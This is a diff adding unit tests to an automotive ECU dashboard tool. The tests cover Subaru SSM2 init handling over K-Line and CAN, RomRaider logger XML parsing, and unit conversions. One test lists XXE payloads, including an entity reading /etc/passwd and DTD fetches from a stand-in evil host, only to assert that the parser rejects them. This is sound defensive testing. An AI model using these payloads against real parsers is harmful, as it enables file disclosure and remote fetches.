@@ -17,14 +17,24 @@ import unittest
 from pathlib import Path
 
 from nulz import settings as dashboard_settings
+from nulz import units as dashboard_units
 from nulz.controller import DashboardController
 from nulz.protocols import (
+    SSM_CMD_CAN_ECU_INIT,
+    SSM_CMD_ECU_INIT,
+    SSM_RESP_CAN_ECU_INIT,
+    SSM_RESP_ECU_INIT,
+    LoggerParamDef,
+    LoggerSwitchDef,
+    LoggerXmlDefinition,
     Obd2Session,
+    ProtocolError,
     RomRaiderLoggerXmlProvider,
     SsmProtocol,
     UdsDidSpec,
     UdsProtocol,
     default_protocol_registry,
+    parse_ssm_init_payload,
 )
 from nulz.rom.defs import (
     AxisDef,
@@ -295,14 +305,32 @@ class UdsProtocolTests(unittest.TestCase):
 
 
 class SsmAndLoggerXmlTests(unittest.TestCase):
-    def _make_ssm_ecu_handler(self, ram_map: dict[int, int]):
-        # ECU ID 4B12784007, cap byte 0 = 0b1111_0000 (P2/P8/P9/S10 supported, P99 unsupported).
-        init_payload = b"\xff\x12\x34\x56" + bytes.fromhex("4B12784007") + bytes([0xF0])
+    def _make_ssm_ecu_handler(
+        self,
+        ram_map: dict[int, int],
+        *,
+        transport_mode: str = "kline",
+        cap_bytes: bytes = bytes([0xF0]),
+        ssm_id_bytes: bytes = b"\x12\x34\x56",
+        ecu_id_hex: str = "4B12784007",
+    ):
+        init_body = ssm_id_bytes + bytes.fromhex(ecu_id_hex) + cap_bytes
 
         def handler(req: bytes) -> bytes:
             cmd = req[0]
-            if cmd == 0xBF:
-                return init_payload
+            if cmd == SSM_CMD_ECU_INIT:
+                # Real Subaru Denso CAN ECUs reject K-Line 0xBF with NRC 0x11.
+                return (
+                    b"\x7f\xbf\x11"
+                    if transport_mode == "can"
+                    else bytes([SSM_RESP_ECU_INIT]) + init_body
+                )
+            if cmd == SSM_CMD_CAN_ECU_INIT:
+                return (
+                    bytes([SSM_RESP_CAN_ECU_INIT]) + init_body
+                    if transport_mode == "can"
+                    else b"\x7f\xaa\x11"
+                )
             if cmd == 0xA8:
                 out = bytearray([0xE8])
                 pos = 2
@@ -326,7 +354,7 @@ class SsmAndLoggerXmlTests(unittest.TestCase):
 
     def test_logger_xml_xxe_rejected_and_ssm_kline_and_can_polling(self) -> None:
         provider = RomRaiderLoggerXmlProvider()
-        # XXE / DOCTYPE must be rejected cleanly.
+        # XXE / ENTITY declarations must be rejected cleanly.
         with self.assertRaises(ValueError):
             provider.load_bytes(b'<!DOCTYPE foo [<!ENTITY xxe "bad">]><logger/>')
 
@@ -351,10 +379,11 @@ class SsmAndLoggerXmlTests(unittest.TestCase):
             0x000090: 0x80,  # D1 P0011 stored (memaddr bit 7)
             0x00008E: 0x40,  # D2 P0300 pending (tmpaddr bit 6)
         }
-        ecu_handler = self._make_ssm_ecu_handler(ram_map)
+        kline_handler = self._make_ssm_ecu_handler(ram_map, transport_mode="kline")
+        can_handler = self._make_ssm_ecu_handler(ram_map, transport_mode="can")
 
-        # 1. SSM2 over K-Line (4800 baud with echo stripping).
-        kline_ser = _FakeKlineSsmSerial(ecu_handler)
+        # 1. SSM2 over K-Line (4800 baud with echo stripping, 0xBF -> 0xFF).
+        kline_ser = _FakeKlineSsmSerial(kline_handler)
         kline_prov = SerialKlineTransport(serial_factory=lambda *_a, **_kw: kline_ser)
         with kline_prov.open(
             TransportConfig(provider_id="serial-kline", interface="ssm", channel="COM4")
@@ -388,16 +417,332 @@ class SsmAndLoggerXmlTests(unittest.TestCase):
                 self.assertTrue(ssm_k.clear_dtcs())
                 self.assertEqual(ram_map[0x000060], 0x40)
 
-        # 2. SSM2 over CAN (ISO-TP 0x7E0/0x7E8).
-        can_conn = _IsoTpLoopbackEcuConnection(ecu_handler)
+        # 2. SSM2 over CAN (ISO-TP 0x7E0/0x7E8, 0xAA -> 0xEA).
+        can_conn = _IsoTpLoopbackEcuConnection(can_handler)
         ssm_can = SsmProtocol().create_session(can_conn, logger_def=defn, transport_mode="can")
         with ssm_can:
             info = ssm_can.read_ecu_info()
+            self.assertEqual(can_conn.tx_payloads[0], bytes([SSM_CMD_CAN_ECU_INIT]))
             self.assertEqual(info.ecu_id, "4B12784007")
+            self.assertEqual(info.extra.get("ssm_id"), "123456")
+            self.assertEqual(
+                {p.key for p in ssm_can.available_parameters()},
+                {"ssm:P2", "ssm:P8", "ssm:P9", "ssm:E2", "ssm:S10"},
+            )
             ssm_can.select_parameters(["P8", "E2"])
             sample_can = ssm_can.poll_once()
             self.assertAlmostEqual(sample_can.values["ssm:P8"], 4000.0, places=2)
             self.assertAlmostEqual(sample_can.values["ssm:E2"], -1.40, places=2)
+
+    def test_ssm_can_init_0xaa_0xea_fallback_and_strict_validation(self) -> None:
+        init_body = bytes.fromhex("A21008") + bytes.fromhex("5204144007") + bytes([0xF3, 0xFA])
+
+        # parse_ssm_init_payload accepts 0xEA and 0xFF by default and enforces expected_response.
+        can_info = parse_ssm_init_payload(bytes([SSM_RESP_CAN_ECU_INIT]) + init_body)
+        self.assertEqual(can_info.ssm_id, "A21008")
+        self.assertEqual(can_info.ecu_id, "5204144007")
+        self.assertEqual(can_info.capability_bytes, bytes([0xF3, 0xFA]))
+
+        kline_info = parse_ssm_init_payload(bytes([SSM_RESP_ECU_INIT]) + init_body)
+        self.assertEqual(kline_info.ecu_id, "5204144007")
+
+        with self.assertRaises(ProtocolError):
+            parse_ssm_init_payload(
+                bytes([SSM_RESP_ECU_INIT]) + init_body,
+                expected_response=SSM_RESP_CAN_ECU_INIT,
+            )
+        with self.assertRaises(ProtocolError):
+            parse_ssm_init_payload(
+                bytes([SSM_RESP_CAN_ECU_INIT]) + init_body,
+                expected_response=SSM_RESP_ECU_INIT,
+            )
+        with self.assertRaises(ProtocolError):
+            parse_ssm_init_payload(b"\xea\xa2\x10")
+
+        # CAN gateway that rejects 0xAA with NRC 0x11 and answers 0xBF -> 0xFF falls back cleanly.
+        def fallback_ecu(req: bytes) -> bytes:
+            if req[0] == SSM_CMD_CAN_ECU_INIT:
+                return b"\x7f\xaa\x11"
+            if req[0] == SSM_CMD_ECU_INIT:
+                return bytes([SSM_RESP_ECU_INIT]) + init_body
+            return b"\x7f" + bytes([req[0], 0x11])
+
+        fb_conn = _IsoTpLoopbackEcuConnection(fallback_ecu)
+        with SsmProtocol().create_session(fb_conn, transport_mode="can") as ssm_fb:
+            fb_info = ssm_fb.ecu_init()
+            self.assertEqual(
+                fb_conn.tx_payloads,
+                [bytes([SSM_CMD_CAN_ECU_INIT]), bytes([SSM_CMD_ECU_INIT])],
+            )
+            self.assertEqual(fb_info.ecu_id, "5204144007")
+            self.assertEqual(fb_info.ssm_id, "A21008")
+
+        # Non-unsupported NRC (0x21 busyRepeatRequest) does not trigger 0xBF fallback.
+        busy_conn = _IsoTpLoopbackEcuConnection(lambda _req: b"\x7f\xaa\x21")
+        with SsmProtocol().create_session(busy_conn, transport_mode="can") as ssm_busy:
+            with self.assertRaises(ProtocolError):
+                ssm_busy.ecu_init()
+            self.assertEqual(busy_conn.tx_payloads, [bytes([SSM_CMD_CAN_ECU_INIT])])
+
+        # Both 0xAA and 0xBF rejected -> raises ProtocolError.
+        reject_conn = _IsoTpLoopbackEcuConnection(lambda req: bytes([0x7F, req[0], 0x11]))
+        with SsmProtocol().create_session(reject_conn, transport_mode="can") as ssm_rej:
+            with self.assertRaises(ProtocolError):
+                ssm_rej.ecu_init()
+            self.assertEqual(
+                reject_conn.tx_payloads,
+                [bytes([SSM_CMD_CAN_ECU_INIT]), bytes([SSM_CMD_ECU_INIT])],
+            )
+
+        # K-Line must send 0xBF and reject 0xEA responses.
+        kline_sent: list[bytes] = []
+
+        def bad_kline(req: bytes) -> bytes:
+            kline_sent.append(req)
+            return bytes([SSM_RESP_CAN_ECU_INIT]) + init_body
+
+        kline_ser = _FakeKlineSsmSerial(bad_kline)
+        kline_prov = SerialKlineTransport(serial_factory=lambda *_a, **_kw: kline_ser)
+        with (
+            kline_prov.open(
+                TransportConfig(provider_id="serial-kline", interface="ssm", channel="COM4")
+            ) as kconn,
+            SsmProtocol().create_session(kconn, transport_mode="kline") as ssm_k,
+        ):
+            with self.assertRaises(ProtocolError):
+                ssm_k.ecu_init()
+            self.assertEqual(kline_sent, [bytes([SSM_CMD_ECU_INIT])])
+
+    def test_romraider_bom_doctype_xxe_switch_capability_and_gauge_units(self) -> None:
+        provider = RomRaiderLoggerXmlProvider()
+
+        # Official RomRaider header: UTF-8 BOM + <!DOCTYPE logger SYSTEM "logger.dtd"[]>.
+        official_xml = (
+            b'\xef\xbb\xbf<?xml version="1.0" encoding="UTF-8"?>\r\n'
+            b'<!DOCTYPE logger SYSTEM "logger.dtd"[]>\r\n'
+            b'<logger version="370">\r\n'
+            b"  <protocols>\r\n"
+            b'    <protocol id="SSM">\r\n'
+            b"      <parameters>\r\n"
+            b'        <parameter id="P2" name="Coolant Temperature" desc="ECT &amp; Temp" '
+            b'ecubyteindex="8" ecubit="6" target="1">\r\n'
+            b"          <address>0x000008</address>\r\n"
+            b"          <conversions>\r\n"
+            b'            <conversion units="Degrees C" expr="x-40" format="0" />\r\n'
+            b'            <conversion units="Degrees F" expr="32+9*(x-40)/5" format="0" />\r\n'
+            b"          </conversions>\r\n"
+            b"        </parameter>\r\n"
+            b'        <parameter id="P7" name="Manifold Absolute Pressure" '
+            b'ecubyteindex="8" ecubit="1" target="1">\r\n'
+            b"          <address>0x00000D</address>\r\n"
+            b"          <conversions>\r\n"
+            b'            <conversion units="kPa" expr="x" format="0" />\r\n'
+            b'            <conversion units="bar" expr="x/100" format="0.000" />\r\n'
+            b'            <conversion units="psi" expr="x*37/255" format="0.00" />\r\n'
+            b"          </conversions>\r\n"
+            b"        </parameter>\r\n"
+            b'        <parameter id="P24" name="Atmospheric Pressure" '
+            b'ecubyteindex="8" ecubit="0" target="1">\r\n'
+            b"          <address>0x000023</address>\r\n"
+            b"          <conversions>\r\n"
+            b'            <conversion units="kPa" expr="x" format="0" />\r\n'
+            b'            <conversion units="bar" expr="x/100" format="0.000" />\r\n'
+            b'            <conversion units="psi" expr="x*37/255" format="0.00" />\r\n'
+            b"          </conversions>\r\n"
+            b"        </parameter>\r\n"
+            b'        <parameter id="P25" name="Manifold Relative Pressure" '
+            b'ecubyteindex="9" ecubit="7" target="1">\r\n'
+            b"          <address>0x000024</address>\r\n"
+            b"          <conversions>\r\n"
+            b'            <conversion units="kPa" expr="x-128" format="0" />\r\n'
+            b'            <conversion units="bar" expr="(x-128)/100" format="0.000" />\r\n'
+            b'            <conversion units="psi" expr="(x-128)*37/255" format="0.00" />\r\n'
+            b'            <conversion units="hPa" expr="(x-128)*10" format="0" />\r\n'
+            b"          </conversions>\r\n"
+            b"        </parameter>\r\n"
+            b"      </parameters>\r\n"
+            b"      <switches>\r\n"
+            b'        <switch id="S1" name="AT Vehicle ID" byte="0x000061" bit="6" '
+            b'ecubyteindex="10" target="1" />\r\n'
+            b'        <switch id="S2" name="Bit Zero Switch" byte="0x000061" bit="0" '
+            b'ecubyteindex="10" target="1" />\r\n'
+            b'        <switch id="S99" name="DPF Glow Relay" byte="0x000070" bit="5" '
+            b'ecubyteindex="10" target="1" />\r\n'
+            b'        <switch id="S100" name="Out Of Range Cap" byte="0x000071" bit="3" '
+            b'ecubyteindex="40" target="1" />\r\n'
+            b'        <switch id="S10" name="Explicit EcuBit" byte="0x000061" bit="7" '
+            b'ecubyteindex="10" ecubit="4" target="1" />\r\n'
+            b'        <switch id="S101" name="Unfiltered Switch" byte="0x000061" bit="2" '
+            b'target="1" />\r\n'
+            b"      </switches>\r\n"
+            b"    </protocol>\r\n"
+            b"  </protocols>\r\n"
+            b"</logger>\r\n"
+        )
+        defn = provider.load_bytes(official_xml)
+        self.assertEqual(defn.version, "370")
+
+        # Harmless DOCTYPE without [] or with whitespace subset also parses cleanly.
+        self.assertEqual(
+            provider.load_bytes(
+                b'\xef\xbb\xbf<?xml version="1.0"?>'
+                b'<!DOCTYPE logger SYSTEM "logger.dtd">'
+                b'<logger><protocols><protocol id="SSM"/></protocols></logger>'
+            ).protocol_id,
+            "SSM",
+        )
+        self.assertEqual(
+            provider.load_bytes(
+                b'<!DOCTYPE logger SYSTEM "logger.dtd" [ \n ]>'
+                b'<logger><protocols><protocol id="SSM"/></protocols></logger>'
+            ).protocol_id,
+            "SSM",
+        )
+
+        # XXE / entity / parameter-entity / notation / external-ref / non-empty subset rejected.
+        malicious_payloads = (
+            b'<!DOCTYPE logger [<!ENTITY xxe "bad">]><logger>&xxe;</logger>',
+            b'<!DOCTYPE logger [<!ENTITY xxe SYSTEM "file:///etc/passwd">]><logger>&xxe;</logger>',
+            b'<!DOCTYPE logger [<!ENTITY % pe SYSTEM "http://evil.invalid/a.dtd"> %pe;]><logger/>',
+            b"<!DOCTYPE logger [<!ENTITY % pe \"<!ENTITY x 'y'>\"> %pe;]><logger/>",
+            b'<!DOCTYPE logger SYSTEM "logger.dtd" [%pe;]><logger/>',
+            b'<!DOCTYPE logger [<!NOTATION n SYSTEM "x">]><logger/>',
+            b'<!DOCTYPE logger [<!ENTITY img SYSTEM "http://evil.invalid/a" NDATA gif>]><logger/>',
+            b"<!DOCTYPE logger [<!ELEMENT logger EMPTY>]><logger/>",
+            b'<!DOCTYPE logger SYSTEM "logger.dtd"[]><logger>&ext;</logger>',
+        )
+        for bad_xml in malicious_payloads:
+            with self.assertRaises(ValueError, msg=f"expected rejection for {bad_xml!r}"):
+                provider.load_bytes(bad_xml)
+
+        # Switch capability filtering: omitted ecubit defaults to bit when ecubyteindex is set.
+        s1_def = defn.param_by_id("S1")
+        s2_def = defn.param_by_id("S2")
+        s99_def = defn.param_by_id("S99")
+        s10_def = defn.param_by_id("S10")
+        s101_def = defn.param_by_id("S101")
+        assert isinstance(s1_def, LoggerSwitchDef)
+        assert isinstance(s2_def, LoggerSwitchDef)
+        assert isinstance(s99_def, LoggerSwitchDef)
+        assert isinstance(s10_def, LoggerSwitchDef)
+        assert isinstance(s101_def, LoggerSwitchDef)
+        self.assertEqual(s1_def.ecu_bit, 6)
+        self.assertEqual(s2_def.ecu_bit, 0)
+        self.assertEqual(s99_def.ecu_bit, 5)
+        self.assertEqual(s10_def.ecu_bit, 4)  # explicit ecubit preserved
+        self.assertIsNone(s101_def.ecu_bit)
+
+        # init_bytes: 3B SSM ID + 5B ECU ID + cap[8]=0x43 (P2,P7,P24) + cap[9]=0x80 (P25)
+        # + cap[10]=0b0101_0001 (bit6=S1, bit4=S10, bit0=S2; bit5=S99 is 0!).
+        init_bytes = bytes(8) + bytes([0x43, 0x80, 0x51])
+        resolved = defn.parameters_for_ecu(capability_bytes=init_bytes)
+        rkeys = {p.key for p in resolved}
+        self.assertEqual(
+            rkeys,
+            {"ssm:P2", "ssm:P7", "ssm:P24", "ssm:P25", "ssm:S1", "ssm:S2", "ssm:S10", "ssm:S101"},
+        )
+        self.assertNotIn("ssm:S99", rkeys)
+        self.assertNotIn("ssm:S100", rkeys)
+
+        # Direct LoggerSwitchDef construction without ecu_bit also filters via effective_ecu_bit.
+        direct_def = LoggerXmlDefinition(
+            switches=(
+                LoggerSwitchDef(id="S_ON", name="On", address=0x61, bit=6, ecu_byte_index=10),
+                LoggerSwitchDef(id="S_OFF", name="Off", address=0x61, bit=5, ecu_byte_index=10),
+            )
+        )
+        direct_params = direct_def.parameters_for_ecu(capability_bytes=init_bytes)
+        self.assertEqual([p.key for p in direct_params], ["ssm:S_ON"])
+        self.assertEqual(direct_params[0].ecu_bit, 6)
+
+        # Unit aliases: "Degrees C" / "Degrees F" normalize and convert accurately.
+        self.assertEqual(dashboard_units.normalize_unit_key("Degrees C"), "degc")
+        self.assertEqual(dashboard_units.normalize_unit_key("Degrees F"), "degf")
+        self.assertTrue(dashboard_units.is_metric_unit("Degrees C"))
+        self.assertTrue(dashboard_units.is_imperial_unit("Degrees F"))
+        self.assertAlmostEqual(
+            dashboard_units.convert_value(100.0, "Degrees C", "Degrees F"), 212.0, places=3
+        )
+        self.assertAlmostEqual(
+            dashboard_units.convert_value(32.0, "Degrees F", "Degrees C"), 0.0, places=3
+        )
+        disp_f, conv_f = dashboard_units.resolve_display_unit("Degrees C", unit_system="imperial")
+        self.assertEqual(disp_f, "degF")
+        assert conv_f is not None
+        self.assertAlmostEqual(conv_f.apply(85.0), 185.0, places=3)
+
+        # P25 relative pressure units normalized to gauge without altering P7 / P24.
+        p7_def = defn.param_by_id("P7")
+        p24_def = defn.param_by_id("P24")
+        p25_def = defn.param_by_id("P25")
+        p2_def = defn.param_by_id("P2")
+        assert isinstance(p7_def, LoggerParamDef) and isinstance(p24_def, LoggerParamDef)
+        assert isinstance(p25_def, LoggerParamDef) and isinstance(p2_def, LoggerParamDef)
+        self.assertEqual([c.units for c in p7_def.conversions], ["kPa", "bar", "psi"])
+        self.assertEqual([c.units for c in p24_def.conversions], ["kPa", "bar", "psi"])
+        self.assertEqual(
+            [c.units for c in p25_def.conversions], ["kPa(g)", "bar(g)", "psi(g)", "hPa"]
+        )
+        self.assertEqual(p2_def.select_conversion(unit_system="metric").units, "Degrees C")
+        self.assertEqual(p2_def.select_conversion(unit_system="imperial").units, "Degrees F")
+        self.assertEqual(p25_def.select_conversion(unit_system="metric").units, "kPa(g)")
+        self.assertEqual(p25_def.select_conversion(unit_system="imperial").units, "psi(g)")
+
+        # Gauge conversion on P25 does not subtract atmospheric pressure twice; P7/P24 stay abs.
+        self.assertAlmostEqual(dashboard_units.convert_value(0.0, "kPa(g)", "psig"), 0.0, places=4)
+        self.assertAlmostEqual(dashboard_units.convert_value(0.0, "bar(g)", "psig"), 0.0, places=4)
+        self.assertAlmostEqual(
+            dashboard_units.convert_value(100.0, "kPa(g)", "psig"), 14.5038, places=3
+        )
+        self.assertAlmostEqual(dashboard_units.convert_value(101.325, "kPa", "psig"), 0.0, places=4)
+        self.assertAlmostEqual(
+            dashboard_units.convert_value(101.325, "kPa", "psi"), 14.6959, places=3
+        )
+
+        # End-to-end controller Metric -> Imperial check for P2 (Degrees C), P25 (gauge), P7 (abs).
+        with tempfile.TemporaryDirectory() as td:
+            ctrl = DashboardController(settings_path=Path(td) / "settings.json")
+            try:
+                from nulz.protocols import ProtocolSample
+
+                ctrl.load_logger_xml(defn)
+                ctrl.ingest_protocol_sample(
+                    ProtocolSample(
+                        protocol_id="ssm",
+                        timestamp=1.0,
+                        values={
+                            "ssm:P2": 100.0,  # 100 Degrees C -> 212 degF
+                            "ssm:P7": 101.325,  # 101.325 kPa abs -> 14.696 psi abs
+                            "ssm:P24": 101.325,  # 101.325 kPa abs -> 14.696 psi abs
+                            "ssm:P25": 0.0,  # 0.0 kPa(g) -> 0.0 psig (not -14.7!)
+                        },
+                        logparam_values={
+                            "P2": 100.0,
+                            "P7": 101.325,
+                            "P24": 101.325,
+                            "P25": 0.0,
+                        },
+                    ),
+                    now=1.0,
+                )
+                ctrl.set_unit_system("imperial")
+                assert ctrl.catalog is not None
+                self.assertEqual(ctrl.catalog.unit_for("ssm:P2"), "degF")
+                self.assertEqual(ctrl.catalog.unit_for("ssm:P7"), "psi")
+                self.assertEqual(ctrl.catalog.unit_for("ssm:P24"), "psi")
+                self.assertEqual(ctrl.catalog.unit_for("ssm:P25"), "psig")
+                p2_val = ctrl.metric_value("ssm:P2")
+                p7_val = ctrl.metric_value("ssm:P7")
+                p24_val = ctrl.metric_value("ssm:P24")
+                p25_val = ctrl.metric_value("ssm:P25")
+                assert isinstance(p2_val, float) and isinstance(p7_val, float)
+                assert isinstance(p24_val, float) and isinstance(p25_val, float)
+                self.assertAlmostEqual(p2_val, 212.0, places=2)
+                self.assertAlmostEqual(p7_val, 14.6959, places=2)
+                self.assertAlmostEqual(p24_val, 14.6959, places=2)
+                self.assertAlmostEqual(p25_val, 0.0, places=3)
+            finally:
+                ctrl.close(timeout=2.0)
 
 
 class UnitsAndTrackerIntegrationTests(unittest.TestCase):
